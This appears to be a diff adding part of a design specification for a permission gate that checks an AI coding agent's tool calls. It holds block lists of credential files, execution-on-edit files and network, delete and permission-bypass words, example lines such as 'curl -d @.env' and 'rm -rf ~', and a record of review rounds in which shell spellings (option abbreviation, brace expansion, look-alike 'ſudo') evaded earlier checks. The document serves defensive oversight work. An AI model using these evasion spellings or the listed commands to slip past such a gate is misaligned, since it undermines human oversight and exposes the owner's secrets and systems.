+| `**/id_ecdsa*` | SSH private key |
+| `**/*.pem` | private key or certificate |
+| `**/*.key` | private key |
+| `**/*.p12` | key store |
+| `**/*.pfx` | key store |
+| `**/.npmrc` | npm tokens |
+| `~/AppData/Roaming/Microsoft/Credentials/**` | Windows Credential Manager store |
+| `~/AppData/Local/Microsoft/Credentials/**` | Windows Credential Manager store |
+| `~/AppData/Roaming/Microsoft/Protect/**` | Windows DPAPI master keys |
+| `~/AppData/Local/Google/Chrome/User Data/**` | browser profile |
+| `~/AppData/Local/Microsoft/Edge/User Data/**` | browser profile |
+| `~/AppData/Roaming/Mozilla/Firefox/**` | browser profile |
+
+#### T3 for writes: git, and edits that become execution (see §9) — `patterns::T3_WRITES` (60)
+
+| Pattern | Reason |
+|---|---|
+| `**/.git/**` | anything under a .git directory, or a .git file: git reads it as configuration |
+| `**/.gitattributes` | textconv/filter drivers run programs on git diff/show |
+| `**/.gitmodules` | submodule URLs and update commands |
+| `**/.husky/**` | git hook scripts (husky) |
+| `**/.pre-commit-config.yaml` | pre-commit hooks run on the next commit |
+| `**/.envrc` | direnv runs it on cd |
+| `**/.vscode/tasks.json` | VS Code tasks (runOn: folderOpen) |
+| `**/.vscode/settings.json` | VS Code settings (terminal profiles, tool paths) |
+| `**/.idea/**` | JetBrains run configurations |
+| `**/.devcontainer/**` | dev container build and post-create commands |
+| `**/.github/workflows/**` | CI workflows run with repository secrets on the next push |
+| `**/Makefile` | run by make |
+| `**/makefile` | run by make |
+| `**/GNUmakefile` | run by make |
+| `**/package.json` | npm scripts run by npm test / npm run |
+| `**/.cargo/config.toml` | cargo runner / rustc-wrapper |
+| `**/.cargo/config` | cargo runner / rustc-wrapper |
+| `**/build.rs` | run by cargo build |
+| `**/pyproject.toml` | Python build backends and tool hooks |
+| `**/setup.py` | run by pip install |
+| `**/conftest.py` | imported by pytest |
+| `**/eslint.config.*` | executed by eslint |
+| `**/vite.config.*` | executed by vite |
+| `**/jest.config.*` | executed by jest |
+| `**/.mise.toml` | mise tasks and hooks |
+| `**/.tool-versions` | selects tool versions (asdf / mise) |
+| `**/Gemfile` | evaluated by bundler |
+| `**/Rakefile` | run by rake |
+| `**/CLAUDE.md` | instructions to later Claude sessions |
+| `**/CLAUDE.local.md` | instructions to later Claude sessions |
+| `**/GEMINI.md` | instructions to later agent sessions |
+| `**/.cursorrules` | instructions to later agent sessions |
+| `**/Cargo.toml` | build = "x.rs" runs a build script |
+| `**/.yarnrc.yml` | yarnPath runs a program |
+| `**/.pnpmfile.cjs` | run by pnpm install |
+| `**/vitest.config.*` | executed by vitest |
+| `**/webpack.config.*` | executed by webpack |
+| `**/babel.config.*` | executed by babel |
+| `**/next.config.*` | executed by next |
+| `**/tox.ini` | tox commands |
+| `**/pytest.ini` | pytest addopts (-p plugins) |
+| `**/setup.cfg` | tool configuration (pytest addopts) |
+| `**/justfile` | run by just |
+| `**/Taskfile.yml` | run by task |
+| `**/docker-compose.yml` | run by docker compose |
+| `**/.github/actions/**` | CI actions run with repository secrets |
+| `**/AGENTS.md` | instructions to later agent sessions |
+| `~/.gitconfig` | git configuration for every repository (core.fsmonitor) |
+| `~/.config/git/**` | git configuration for every repository |
+| `~/Library/LaunchAgents/**` | macOS login agents |
+| `~/.local/bin/**` | programs early on PATH |
+| `~/.bash_aliases` | sourced by shell rc files |
+| `~/.oh-my-zsh/**` | sourced by zsh start-up |
+| `~/.p10k.zsh` | sourced by zsh start-up |
+| `~/.config/zsh/**` | sourced by zsh start-up |
+| `~/.vimrc` | run by vim |
+| `~/.tmux.conf` | run by tmux |
+| `~/.hammerspoon/**` | run by Hammerspoon |
+| `~/.config/direnv/**` | direnv configuration |
+| `~/.cargo/config.toml` | cargo runner for every project |
+
+- `T3_PRIVILEGE` (privilege escalation): `sudo`, `su`, `doas`, `pkexec`, `runas`, `gsudo`
+- `T3_PUSH_PUBLISH` (push, publish or upload (git push, npm publish, twine upload, docker push, gh release)): `push`, `publish`, `release`, `upload`
+- `T3_CLOUD_CLIS` (cloud or hosting CLI that can change remote state): `az`, `aws`, `gcloud`, `gsutil`, `kubectl`, `helm`, `terraform`, `tofu`, `pulumi`, `vercel`, `netlify`, `heroku`, `fly`, `flyctl`, `firebase`, `doctl`, `wrangler`, `cdk`, `sam`, `eb`, `serverless`, `gh`, `ansible-playbook`
+- `T3_PERMISSION_FLAGS` (changes an agent's permission mode): `--dangerously-skip-permissions`, `--allow-dangerously-skip-permissions`, `--permission-mode`, `--permission-prompt-tool`, `bypasspermissions`, `defaultmode`
+- `DELETE_COMMANDS` (deletes files): `rm`, `rmdir`, `unlink`, `shred`, `srm`, `trash`, `remove-item`, `ri`, `del`, `erase`, `rd`
+- `RECURSIVE_DELETE_MARKERS` (recursive delete): `-delete`, `clean`, `--delete`, `-recurse`
+- `NETWORK_SEND_COMMANDS` (sends data over the network): `nc`, `ncat`, `netcat`, `socat`, `scp`, `sftp`, `ftp`, `rsync`, `telnet`
+- `FETCH_BODY_FLAGS` (network request with a body): `--json`, `-F`, `--form`, `--form-string`, `-T`, `--upload-file`, `--post-data`, `--post-file`, `--body-data`, `--body-file`, `-Body`, `-InFile`, `-body`, `-infile`
+- `FETCH_COMMANDS`: `curl`, `wget`, `http`, `https`, `xh`, `invoke-webrequest`, `iwr`, `invoke-restmethod`, `irm`
+- `MUTATING_METHODS`: `post`, `put`, `patch`, `delete`
+- `T3_DEPLOY_SUBSTRING`: any word containing `deploy`
+- `BYPASS_REFUSED_WORDS` (names CoAgent's own programs or an agent program (refused with approvals off)): `coagent`, `coagentd`, `coagent-hook`, `coagent-mcp`, `claude`
+
+Command words are compared case-insensitively against every word of the command after quote removal (and against the
+last path component of each word), anywhere in the line — not only in command position, which only raises scrutiny.
+Recursive delete = a delete command with a recursive flag, `find … -delete`, `git clean`, `rsync --delete*`,
+PowerShell `-Recurse`. Fetch with body = a fetch command plus a body flag (exact case), a word starting with `--data`
+or `-d`, or a mutating method (also glued: `-XPOST`).
+
+## 5. Shell commands: there is no recogniser
+
+**In plain words.**
+- The gate does not understand shell commands.
+- It asks about every one of them, in red, every time.
+- The only way to let a shell command run without a card is to put that exact command on your own list
+  beforehand.
+- What the gate still checks in command text can turn a red card into a refusal, or add a line to it. It is a
+  help, not a guarantee.
+
+**The rule.** Every `Bash` and every `PowerShell` tool call is `execute` at tier **T3**, on every host, whatever
+its text (`Reason::ShellExpansion`):
+- it is asked every time, with the red card;
+- it is never batchable, has no "allow for the session" option, and is never allowed by a session approval of any
+  kind, by resource memory or by a grant (a grant's `execute` lines are kept and shown, but never allow anything);
+- with no surface it is denied.
+
+The card carries one fixed sentence: *"the gate does not understand shell commands and cannot tell what this one will
+touch"* (`shell::SHELL_SENTENCE`). Reads and searches are classified only when they arrive through Claude Code's own
+structured tools (`Read`, `NotebookRead`, `LS`, `Glob`, `Grep`). Nothing in a command's text lowers scrutiny or
+classifies the command. There is no PLAIN class (addendum 5; the code is in
+`crates/coagent-policy/_quarantine_2026-11-17_plain-opaque/`).
+
+**The one escape hatch: the owner's exact-command list** (`State::owner_commands`, `State::add_owner_command`,
+`OwnerCommand`). An entry is:
+- the shell tool (`Bash` or `PowerShell`);
+- the byte-exact command text;
+- a canonical working directory.
+
+A call matches only when all three are equal, the hook's working directory has no symlink in it, and the call does
+not ask to run outside the sandbox (`dangerouslyDisableSandbox: true`: the owner listed the command, not the bypass;
+addendum 7). Nothing is parsed: no wildcard, no prefix, no case folding. A match is allowed with the reason **"on the owner's exact-command
+list"** (decision step 7b). It is still denied if a deny scan hits (exclusions, hard deny, bounds, stop, pause),
+and asked after the link closed with the session tainted.
+
+**Only the owner's own input may populate the list.** The caller fills it from configuration the owner typed, for
+example a file the owner edits before the session, outside the agent's reach. It is never filled from:
+- a card click or any answer to a card (`resolve` returns no such thing);
+- a peer's proposal;
+- a grant document;
+- anything the agent or a peer wrote.
+
+An entry trusts everything the shell does with that text.
+
+**The scans** are best-effort and raise-only. They run after the size bounds (§8), in time linear in the text, and stop
+collecting candidates past the word bound. They can only turn the T3 ask into a DENY, or add a true reason line:
+- **Names:**
+  - a word naming a hard-deny path denies the command;
+  - a word naming an excluded path denies it without naming it;
+  - a credential path, a T3-write file or an ancestor of a home/absolute-rooted credential path (`~`, `/`) adds its
+    reason line.
+
+  Names are also found inside words:
+  - an attached option argument (`-o.zshrc`, `-o/x/.zshrc`, `-tdir`);
+  - an argument after `=`, `,` or `:`;
+  - every suffix of an option word that starts at `/` or `~`;
+  - a name after an `@` (`@.env`, `-d@.env`, `f=@.env`), read after every other name so that it never pushes another
+    name out of the bound (POLICY-AT).
+
+  Each is matched after tilde and path normalisation, and by name.
+- **Dialects:**
+  - In PowerShell text, `\` separates path components and the backtick escape is dropped, so
+    `.claude\settings.json` is seen (round-4 B2).
+  - In Bash text, quotes and backslashes are dropped. A `$'…'` is decoded in one pass, and each word gets at most 8
+    "zipped" brace variants (variant `i` takes the `i`-th alternative of every group: `~/.zsh{rc,env}` gives
+    `~/.zshrc` and `~/.zshenv`). Only words of at most 2 048 bytes get these variants.
+  - This is not the shell's expansion and does not try to be. It exists so that a spelled-out protected name is
+    still refused. A spelling it misses is still a red card. The exponential brace expansion and the `$HOME`
+    rewrite of addendum 4 are gone (round-4 M1).
+- **Reason lines:**
+  - every word, its last path component and their N8-folded forms (`ſudo` → `sudo`) are compared with the T3 word
+    lists (privilege, push/publish, cloud CLIs, deploy, permission flags, recursive delete, request bodies, network
+    send);
+  - `patterns::RUNS_GIVEN_CODE` adds "names a shell or interpreter that can run code given to it as text or on a
+    pipe" (`| sh`, `python3 -c`, `pwsh -enc`, `iex`, `xargs`; round-4 M2).
+- **Globs:** a glob word counts only for what it spells out for the exclusion deny and the credential and T3-write
+  lines. The hard-deny list keeps the glob over-match.
+
+**What the owner will see** (the round-3 gate's 79 everyday developer commands, default exclusions, re-measured
+2026-11-17 after addendum 5):
+- **12 refused:** each names an excluded file (`.env…`, `cert.pem`, `id_ed25519.pub`, `config/app.key`, `~/.ssh`,
+  `old.key`);
+- **67 red cards**, each asked every time;
+- **0 ordinary asks**;
+- **0 automatic.**
+
+Every terminal command an agent runs stops for a red card with a 5-second read delay, unless it is on the owner's
+exact-command list.
+
+## Why shell commands are always red
+
+1. Round 1 (`e260fed`): an allow-list recogniser was broken by GNU option abbreviation, `grep --recur`, bfs `-rm`,
+   `cd -` and git reads running repository-configured programs.
+2. Round 2 (`379332d`): a default-deny rebuild was broken by the logical `cd ..` through symlinks, a `/` in an ugrep
+   glob, zsh `$?[PATH=7]`, options after operands, pwsh `ls` → `/bin/ls`, and APFS case folding. The recogniser
+   was removed.
+3. Round 3 (`0e7f83f`): the raise-only scan was evaded by the shell's own expansion: braces, attached option
+   arguments, ANSI-C quoting, and look-alike command names (`ſudo`).
+4. Round 4 (`9170425`): the PLAIN alphabet failed because literal words change meaning. `printf -v HOME` moves
+   `~/`; PowerShell `\` paths were unseen; `'eval'` reached refused builtins; `cd` stepped into credential folders.
+5. Each round broke one assumption: that the gate knows from the text what the shell will do. A sound PLAIN
+   would be a structure, a recogniser again. Decision: Friday, confirmed by the owner 2026-11-17: "Keep it: every terminal command asks".
+
+## Why there is no shell recogniser
+
+1. Round 1 (NO GO at `e260fed`): a known-command-minus-dangerous-options recogniser was broken by GNU long-option
+   abbreviation (`sort --o=FILE`, `--compress-prog=` ran a program 9 893 times), `grep --recur` reading an excluded
+   `.env`, bfs's `-rm`, `cd -`, and git reads running repository-configured programs.
+2. The default-deny rebuild (exact option spellings, 27 221 spellings tested) closed all of those.
+3. Round 2 (NO GO at `379332d`) then broke it on six dimensions that are not option spellings:
+   - `cd ..` is logical in zsh/bash through a directory symlink, while the gate resolved it physically;
+   - a `/` in an ugrep `--include` glob turns `-r` on;
+   - `"$?[PATH=7]"` assigns in zsh;
+   - macOS tools take an option after the first operand as a file;
+   - pwsh on Unix runs `/bin/ls` for `ls`;
+   - APFS full case folding.
+4. Each round found a new dimension of one assumption: "we know what the shell and this program will do with this
+   line". The gate judged that the list will not close.
+5. The code is kept, not compiled, in `crates/coagent-policy/_quarantine_2026-11-17_shell-recogniser/`. Verdicts:
+   `gate_M2_POLICY_verdict.md` and `gate_M2_POLICY_r2_verdict.md`.
+
+## 6. Dialects
+
+**Path globs** (exclusions, grant path scopes, the built-in lists): components separated by `/`; `**` as a whole
+component matches zero or more components (so `dir/**` also matches `dir` itself); `*` matches any run of characters
+inside one component, `?` one character; everything else literal. No regular expressions, classes, braces or escapes;
+`.` and `..` components, empty components, backslashes and more than 32 components are refused. Roots: `<ws>/…`
+(each workspace root), `~/…` (the session user's home), `/…` (absolute); a relative pattern means `**/…` for
+exclusions and is refused in a grant. Grant scopes match the CANONICAL target, exact case. A recursive read is
+covered by a grant only if the scope ends in `/**` and its head matches the root or an ancestor.
+
+**Commands** (grant `execute.commands`): validated and kept for the owner to see; they **never allow anything**, since
+every shell command is T3 (§5). The owner's exact-command list (§5) is the only exact-text allow, and a grant can never
+add to it.
+
+**Domains** (grant `fetch.domains`, approvals "fetches from"): an exact lower-case host, or `*.suffix` for strict
+subdomains. A URL's host is `None` (never matches) when the URL has another scheme, user-info, a backslash,
+percent-encoding, whitespace, non-ASCII, an IP literal in brackets or an empty host. WebSearch never matches a domain.
+
+**MCP tools** (grant `service.tools`): `server:tool` with `*`/`?` in the tool part only. **No third-party tool is
+on the known-tools list (§3a), so every `service` call is T3 and a grant's `service` line allows nothing** (step 8
+comes before the grant). The line is still validated and kept for the owner to see.
+
+## 7. Cards, reasons and scopes are display-safe; session scopes are narrow
+
+Every `String` on a `Card`, every `DenyReason::text()` and every `Scope::label()` goes through ONE function,
+`text::visible`: `\` becomes `\\`; control characters, line and paragraph separators, bidirectional overrides /
+embeddings / isolates / marks, zero-width and other invisible format characters, variation selectors and tag
+characters become `\u{hex}`. A field is cut at 1 000 characters with `…[truncated: N more characters]`, EXCEPT the shell
+command, which is the action itself and is shown WHOLE (gate N7). It is bounded at 64 KiB; over that it is denied. `Card.options`
+carry raw `Scope` data for matching; a renderer shows a scope only through `Scope::label()`. (Gate M8; a test feeds 21
+such characters through every card-producing path.)
+
+Session scopes are deliberately narrow (03 §5.2): reads/searches through the Read/LS/Glob/Grep tools (never shell
+text) → "reads under `<the file's directory or the search root>`" (never `/`, the home directory or an ancestor of it — those fall back to "this exact call"); edits of one file
+→ "edits to this file"; a shell command → none (it is T3; a stored `Scope::ExactCommand` allows nothing); WebFetch → "fetches from `<host>`"; everything else → "this exact call" (input hash). None for T3 and
+none when the action may read excluded files. Session approvals do not distinguish the main agent from its subagents
+(`agent_id` is not part of a scope: DECISIONS FOR THE OWNER).
+
+## 8. Bounds, time and the no-panic guarantee (gate M6)
+
+Every bound is checked BEFORE the work it limits. Over a bound the input is `Uncertain` (normaliser) or denied
+(`TooLargeToCheck`, decision step 4), never processed further:
+
+| Bound | Value | Over it |
+|---|---|---|
+| `execute` text scanned for protected paths | 64 KiB | not scanned; denied |
+| distinct words of an `execute` checked as paths | 160 | denied |
+| path components across those words (the work is words × depth) | 2 048 | denied |
+| path | 2 048 bytes, 64 components | `Uncertain` without any system call; an action targeting it is denied |
+| free text checked against the exclusions | the 1 000 characters a card can show + 200, read twice (POLICY-B): by the base's scan, at most 161 distinct pieces (a word with `=`, `:` or `,` counts as more than one; JSON keys included), and by a second scan of the same characters that splits them at blanks first, a JSON escape (line break, tab, quote, backslash, `\uXXXX`) read as a blank, every distinct piece the scan makes: a name written as a word of its own (between blanks, on its own line, after a comma, a colon, an equals sign or an `@`, or in quotes) is a piece; a name glued to other punctuation (a full stop, question mark, exclamation mark or ellipsis after an exactly listed name, brackets, stars, underscores, tildes, curly quotes, a long dash, `#`, `+`, `%`, a zero-width character) or inside Chinese or Japanese text without blanks is not a piece of its own and is not checked (measured by the independent check of POLICY-B); the second scan's bound: 1 024 pieces (`MAX_FREE_PIECES`) and 8 000 units of work (`MAX_FREE_WORK`: 16 per piece, one per path component, one per 8 characters other than `/` and `\`; a short word, at most two characters and none of `.`, `/`, `\`, weighs 6, so a long list of distinct short words is bounded by the 1 024 pieces and is checked, not refused: the owner's ruling) | over the second scan's bound: denied as too large, not cut. Measured (POLICY-B, units through `WebSearch`): built texts the base answered and this bound refuses: a 1 300-character word of letters joined by `@` (31 065), words `x<i>{a,b,c,d,e,f,g,h}` (8 999), the option words `-/a/a/…` (114 156), `-////…` (16 482), `-~~~~…` (83 451), `-/~@a…` (137 638) and two of them (76 264), a word of `@` (83 575), `@a/@a/…` (39 525), words `-/a<i>/b/c{1,…,8}` (15 809), `-/a/a/…` over half the window (13 812) and over 0.7 of it (43 017), `-{1,…,8}////…` (16 480), `-/@a…{1,…,8}` (2 745 198), `-/~@a…` with a `$'…'` copy (59 040); every ordinary text measured (the independent check's ordinary corpus and this lane's 23 kinds, through five tools) is admitted, the largest at 4 371 (a diff removing deep paths, filled to the window, as a web fetch prompt); a list of 650 distinct CJK characters between blanks as a web fetch prompt is admitted at 3 600. Text after the first 1 200 characters of a field: not checked against the exclusions |
+| pattern | 32 components | refused at compile time |
+| hook JSON nesting | serde_json's limit (128) | parse error |
+
+The normaliser does one `realpath` and then a FORWARD walk of at most 64 `lstat`s. An existing path deeper than 64 is
+refused too, even through a short symlink spelling. Glob matching is iterative: linear for the common pattern shapes,
+compared from the most distinctive component, and a bounded table otherwise. Nothing recurses on input-controlled
+depth, and the deny lists are indexed.
+
+Measured in the debug test build (`tests/t14_gate_return.rs`, median of three, 2026-11-17, after addendum 3):
+- an 8 KiB read-like shell line at the bounds: 18 ms;
+- an `execute` at the words × depth bound: 15 ms;
+- a 64 KiB prompt: 10 ms;
+- a 64-component write against 40 patterns of 31 components: 0.2 ms;
+- every over-bound input is denied in under 20 ms.
+
+Measured after addendum 5 (`tests/t17_addendum5.rs::m1_blow_up_inputs_are_fast`, debug build, median of three):
+- the round-4 gate's blow-up inputs were 109 s (`cat {a,b,c}`×17, 123 bytes) and 153 s (`{a,b}x`×9 000) at
+  `9170425`; they now take 2–6 ms;
+- every 64 KiB shape now takes at most 39 ms;
+- the test asserts 50 ms for the short shapes and 250 ms for the 64 KiB ones.
+
+Since addendum 7 each time-limited case (`q01::z_timing`, `t17::m1_blow_up_inputs_are_fast`) is run five times and the
+SMALLEST time is asserted: `decide` reads no clock, so only the wall clock can time it, and that is noisy on a busy
+machine. A real regression is extra work on every run, so it still fails all five.
+
+**Guarantee:** no input that reaches `HookInput::parse`, `classify`, `decide`, `resolve` or `Scope::label` can make
+this crate panic, and bounded input means bounded time. Tested by a property test that feeds 4 000 generated hook
+inputs (random tools, control/bidi/non-ASCII characters, huge commands, malformed paths, both hosts, every surface)
+through all of them under `catch_unwind`.
+
+## 9. A workspace-edit grant auto-allows these — edits that become execution
+
+A grant's `edit` scope (T1 inside the workspace, T2 outside) would let the agent write files that run code on a later
+"read" or on the owner's next ordinary command. The conservative default implemented now (pattern-list change only):
+writes to all of the following are **T3** (always asked, never granted) — see the generated `T3_WRITES` table in §4:
+
+- git: every path component named `.git` (file or directory, any depth: config, `commondir`, `modules/*/config`,
+  `worktrees/*/config*`, `info/**`), `.gitattributes`, `.gitmodules` (`.git/hooks/**` stays a hard deny);
+- run on the owner's next command or editor open: `.husky/**`, `.pre-commit-config.yaml`, `.envrc`,
+  `.vscode/tasks.json`, `.vscode/settings.json`, `.idea/**`, `.devcontainer/**`;
+- build, test and tool configuration: `Makefile`/`makefile`/`GNUmakefile`, `package.json`, `.cargo/config(.toml)`,
+  `build.rs`, `pyproject.toml`, `setup.py`, `conftest.py`, `eslint.config.*`, `vite.config.*`, `jest.config.*`,
+  `.mise.toml`, `.tool-versions`, `Gemfile`, `Rakefile`;
+- added after the round-2 gate (N13): `Cargo.toml`, `.yarnrc.yml`, `.pnpmfile.cjs`, `vitest/webpack/babel/next.config.*`,
+  `tox.ini`, `pytest.ini`, `setup.cfg`, `justfile`, `Taskfile.yml`, `docker-compose.yml`;
+- runs elsewhere: `.github/workflows/**`, `.github/actions/**`; later sessions: `CLAUDE.md`, `CLAUDE.local.md`,
+  `AGENTS.md`, `GEMINI.md`, `.cursorrules`;
+- under a `~/**` edit grant: `~/.gitconfig`, `~/.config/git/**`, `~/Library/LaunchAgents/**`, `~/.local/bin/**`,
+  `~/.bash_aliases`, `~/.oh-my-zsh/**`, `~/.p10k.zsh`, `~/.config/zsh/**`, `~/.vimrc`, `~/.tmux.conf`,
+  `~/.hammerspoon/**`, `~/.config/direnv/**`, `~/.cargo/config.toml`.
+
+**Not covered** (no pattern can name them): a planted bare repository's `config` anywhere in the workspace (mitigated:
+git is `execute`), `npm test *`-style grants on programs that read workspace configuration (an edit grant plus such an
+execute grant is arbitrary code), source files a build or test runs. Whether these files should stay T3, and whether
+`~/**` edit grants should be allowed at all, are DECISIONS FOR THE OWNER.
+
+## 10. Every place the engine is deliberately conservative
+
+1. A path that cannot be canonicalised with certainty (missing parent chain with `..`, dangling symlink, permission
+   error, non-UTF-8, `~user`, relative path without an absolute cwd, `/dev/fd/N/…`, automount roots, over the bounds)
+   is OUTSIDE every workspace and never matched by an allow-side pattern.
+2. Containment and grant matching use the canonical path with exact case; deny-side matching folds case and also
+   tries the lexical and raw spellings.
+3. Exclusions are a **deny**, not an ask without the name.
+4. A recursive Glob/Grep whose root could contain an excluded path (any exclusion, including `**/…` ones) is never
+   auto-allowed: no session approval, no memory, no grant, no session option on its card. With the default exclusions
+   (which include `**/.env*`) every such search is asked every time.
+5. A recursive Glob/Grep whose root could contain a home- or absolute-rooted credential path is T3. A shell command
+   naming an ancestor of one (`~`, `/`, `/Users`) is T3. A `Grep` whose `glob` field's last part a credential name
+   pattern matches (`.env*`, `*.pem`, `id_rsa*`, …; `Grep {"glob": ".env*"}`) is T3 with that pattern's reason, and
+   denied when that file name is excluded; a `glob` it does not match (`*`, `*.env`, a `{…}` list, a bracket spelling such as `.e[n]v*`) is read as before,
+   and `Glob`'s own pattern is not checked this way (KNOWN-TOOLS C1, measured by `t30` rows (i)).
+6. Shell text is scanned for paths, only to deny or add a reason line (every shell command is T3 already):
+   - naming a hard-deny path denies the command;
+   - naming a credential or T3-write path adds its reason line;
+   - naming an excluded path denies it (also matched by name, since no `cd` is tracked);
+   - an unquoted glob that could name such a path counts as naming it;
+   - quoted strings and escaped words are kept whole;
+   - a name after an `@` (`curl -d @.env`) is read too, after every other name, so that it never pushes another name
+     out of the bound (POLICY-AT);
+   - naming an ancestor of a home/absolute-rooted hard-deny path denies only when the command deletes or moves
+     (`rm -rf ~`).
+7. T3 command words count anywhere in the line, not only in command position (`make deploy`, `echo sudo`).
+8. Every `curl`/`wget` with a body flag is T3 (the domain is not parsed from command text).
+9. `dangerouslyDisableSandbox: true` on a call is T3, and the owner's exact-command list never waives it (addendum 7).
+10. `sandbox_required_for_execute` is still parsed (default TRUE when absent); it no longer matters, because a grant
+    never allows a shell command.
+11. On every host, a grant never auto-allows a shell command (Bash or PowerShell), which covers decision N3 (a).
+12. The owner's exact-command list applies only from the entry's canonical working directory, never through a
+    symlink, and never after the link closed with the session tainted (step 7 comes first).
+13. A grant does not apply when anyone whose text is in the agent's context is not a subject.
+14. A share whose scanner verdict is unknown is treated as flagged (T3).
+15. Every shell command is `execute` (git included); every `.git` path component and the §9 files are T3 for writes.
+16. After the link closes, only T0 reads are auto-allowed.
+17. `TerminalPrompt` under `permission_mode: dontAsk` is treated as no surface.
+18. Every MCP tool other than our own `share`/`send` is `service` and strict (T3), our own other names included
+    (§3a).
+19. Unknown fields anywhere in a grant are refused; a grant's subjects must be verified members; `issued_at` in the
+    future, an expiry not after issue, more than 8 h, or already expired are refused; `max_actions`/`max_edit_files`
+    of 0 are refused.
+20. Over any bound of §8, the action is denied rather than partly checked.
+21. Deny-side name comparison folds compatibility characters and case (N8); allow-side comparison never does.
+22. Every shell command is T3: never batchable, never session-approvable, never granted (addendum 5).
+23. A session "this exact command" approval allows nothing; only the owner's own exact-command list does.
+24. Any tool input executed as a shell command is a terminal command: `Monitor`'s `command`, and a string `command`
+    field on an unknown or third-party tool, `ExitWorktree`, the subagent tool or a taught `other` tool (both shells'
+    scans run on the latter). A named arm whose tool never executes that field (`Read`, `Write`, `Glob`, `WebFetch`,
+    …; §3) ignores it. The owner's list applies only to `Bash` and `PowerShell` themselves (addendum 7).
+25. A tool the gate has not been taught asks every time, on a red card, whatever its input holds; so do
+    `ExitWorktree` and a subagent call that is not local (§3a, POLICY-STRICT).
+26. The "both agree" mode (§2 steps 7c/7d) applies only while `now < expires_at` (strictly before; at `expires_at`
+    it is off) and only to a session named in `bound_sessions`, byte-exact; an empty set binds nothing. An expired or
+    unbound mode returns exactly what `decide` returns.
+27. In the mode, a shell command is allowed only with `shell_verified` AND the tool `Bash` itself; `PowerShell`,
+    `Monitor` and a `command` field on any other tool keep asking even with the sandbox verified (review F-6 item 3).
+28. In the mode, the refused classes are checked BEFORE the shell rule, so a refused shell command is refused (not
+    asked) with or without a verified sandbox.
+29. In the mode, every recursive search that may read an excluded file is refused (INTERPRETATION, review Q-4, open
+    for the owner). With the default credential exclusions (`**/.env*`) that is every recursive search.
+30. In the mode, a write is refused when ANY matching `T3_WRITES` row is home-rooted or `.git/**`, not only the first
+    one the list names (`~/.cargo/config.toml` first matches the anywhere-row `**/.cargo/config.toml`); for command
+    text the home rows are also matched by name anywhere (`x/.gitconfig`). Other `T3_WRITES` rows (workspace build
+    files, `CLAUDE.md`) stay allowed (INTERPRETATION, review Q-3, open for the owner).
+31. In the mode, a gate-file read is a READ-role target (`Read`, `LS`, `Glob`/`Grep` roots) matching the hard-deny set
+    exactly, or, for a recursive root, a home- or absolute-rooted hard-deny pattern that could lie below it (the same
+    matching the credential check uses). An anywhere-pattern below a recursive root (a project `.claude/` inside a
+    searched workspace) does not count (§11). A shell command's working directory is not a read.
+32. When an action carries several refused classes, the deny names the first in `RefusedClass::ALL`'s order.
+33. In the mode, a tool's own path target (`Read`, `SearchRoot` of both kinds, `Write`, `Delete`, `MoveFrom`, `MoveTo`)
+    or a shell command's working directory (`Cwd`) that is not `NormPath::Certain` is refused ("a path the gate could
+    not resolve"). Why: an unresolved root matches no rooted credential, gate or exclusion pattern, so without this a
+    search with an empty `path` carried none of those facts and the mode allowed it (the check's M-1); every relative
+    path of a shell command hangs on its working directory. With the mode absent nothing changes: such a target is a
+    card (`UnresolvablePath`), as before. Where the mode never allows a shell command (the sandbox not verified, or a
+    shell tool other than `Bash`), a shell command whose working directory the gate cannot resolve is REFUSED in the
+    mode instead of shown as a card, because step 7c runs before step 7d (the re-check's m-A; `t21`
+    `unresolved_shell_cwd_is_refused_even_where_the_mode_never_allows_shell`).
+34. In the mode, a `WebFetch` whose URL has no host `url_host` can read is refused ("a fetch that is not to a web
+    address"), with the one parser the grants use, so the spellings it distrusts (user-info, backslash,
+    percent-encoding, whitespace, non-ASCII, a bracketed IP literal) are refused too, not only `file://` and URLs with
+    no scheme (the check's N-3). `Monitor`'s `ws` URL (a shell command) and `WebSearch` (no URL) are not fetches here.
+35. In the owner's ALLOW, the refused classes of rules 28-34 hold exactly as in the "both agree" mode (one list, one
+    order, one function), in BOTH positions of the terminal setting: with `StillAsk` a refused shell command is
+    refused, not asked, because step 7c runs before step 7d (as rule 33 says for the both-agree mode).
+36. In the owner's ALLOW, a shell command is allowed only with the terminal setting `Allowed` AND the tool `Bash`
+    itself; `PowerShell`, `Monitor` and a `command` field on any other tool keep asking (FR-A3; `t25` measures the
+    refused classes through all three terminal tools so the rule can be widened by one line). The sandbox state is
+    NOT read.
+37. The owner's ALLOW applies only to a session named in `bound_sessions`, byte-exact; an unbound session, an empty
+    set or no view returns exactly what `decide` returns. It has no end time; the caller ends it.
+38. The owner's ALLOW is not a field of `State` and derives no serialisation: it is never read from disk (P8). It is
+    an input; nothing in this crate sets it, either way (P5).
+39. (No rule: POLICY-NOTES item 1, "a terminal command asks while anything is excluded", was not built; the owner
+    chose to keep terminal commands unasked and state the limit, his ruling of 2026-11-25, §11. Rules 40-42 keep their
+    numbers.)
+40. In the owner's ALLOW, `dangerouslyDisableSandbox` present with any value but the JSON `false` is refused as
+    switching the sandbox off, for every tool and in both positions; with no mode `classify` still reads only a JSON
+    `true` (`Action.sandbox_disabled` is unchanged). A shell command with an empty command text is never owner-allowed:
+    it asks (POLICY-NOTES item 3, the check's n-2).
+41. In the owner's ALLOW, the agent-program word class also refuses the spellings of one closed list: one trailing
+    `.exe`/`.cmd`/`.bat`/`.ps1` removed, an `@` suffix after the first character removed, and the word `claude-code`
+    (the coordinator's ruling FR-7, the one `patterns.rs` asks for). `BYPASS_REFUSED_WORDS` itself is not changed
+    (POLICY-NOTES item 2, the check's m-2).
+42. In the owner's ALLOW, an action whose hook working directory was not absolute (`rel`, `./x`, `""`, `~/x`) is
+    refused as a path the gate could not resolve, every tool, both positions. Absolute means `Path::is_absolute` of the
+    platform the crate is built for. The both-agree limit M-1b (§11) is unchanged (POLICY-NOTES item 4, the check's
+    n-3).
+
+## 11. Known limits (what the gate does NOT guarantee here)
+
+- The scans of shell text are a help, not a guarantee. Aliases and shell functions, PATH lookups, variables the
+  command sets (`printf -v HOME`), the directory a `cd` reaches, and what a program does with its arguments are all
+  invisible to them. A command whose dangerous target is hidden from the scans is still a red card, asked every
+  time; it is never allowed unless it is on the owner's exact-command list, which trusts everything that text does.
+- **Time of check to time of use:** everything is resolved when the hook fires. The tool runs later, and a parallel
+  tool call, or an approved/granted command, can swap a symlink between the two. The crate cannot guarantee that the
+  path checked is the path used.
+- What an approved command does beyond its text (03 §9.6 R1). On native Windows nothing contains it (04 §5.4).
+- The Windows normaliser and Windows pattern counterparts are UNTESTED (type-checked for `x86_64-pc-windows-msvc`
